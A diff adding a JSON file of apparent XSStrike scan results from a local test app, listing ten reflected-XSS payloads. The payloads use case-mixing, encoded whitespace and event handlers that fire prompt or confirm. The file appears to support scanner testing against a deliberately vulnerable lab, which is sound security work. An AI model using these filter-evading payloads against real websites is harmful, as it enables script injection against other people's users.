@@ -1,0 +1,82 @@
+[
+  {
+    "url": "http://localhost:9090/xss/reflect/js_script_close",
+    "parameter": "in",
+    "payload": "<A%0aonmOUSEoVeR%0d=%0d(prompt)``%0dx>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://localhost:9090/xss/reflect/js3_notags",
+    "parameter": "in",
+    "payload": "<a%0aoNMouSeoveR%0a=%0a(prompt)``%0dx>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://localhost:9090/xss/reflect/basic_in_tag",
+    "parameter": "in",
+    "payload": "<d3V%09ONmoUseOVeR+=+a=prompt,a()%0dx>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://localhost:9090/xss/reflect/doubq1",
+    "parameter": "in",
+    "payload": "<A/+/OnmoUsEOvEr+=+a=prompt,a()%0dx>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://localhost:9090/xss/reflect/oneclick1",
+    "parameter": "in",
+    "payload": "\\\"%0dAUTofocuS%0donfoCus=confirm()%0d\\\"",
+    "confidence": 7,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://localhost:9090/xss/reflect/textarea2",
+    "parameter": "in",
+    "payload": "<HTMl/+/OnPOInTereNteR%0a=%0a[8].find(confirm)>",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://localhost:9090/xss/reflect/textarea1",
+    "parameter": "in",
+    "payload": "<D3V%0aonpOintERENteR%0d=%0d(prompt)``%0dx>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://localhost:9090/xss/reflect/js4_dq",
+    "parameter": "in",
+    "payload": "<a%09oNpOInTErENTEr%0d=%0da=prompt,a()>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://localhost:9090/xss/reflect/onmouseover_unquoted",
+    "parameter": "in",
+    "payload": "><HTml%0aONmOUseOveR%0d=%0dconfirm()%0dx//",
+    "confidence": 9,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://localhost:9090/xss/reflect/js6_sq",
+    "parameter": "in",
+    "payload": "<A%09onPOintErENteR%09=%09a=prompt,a()>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  }
+]
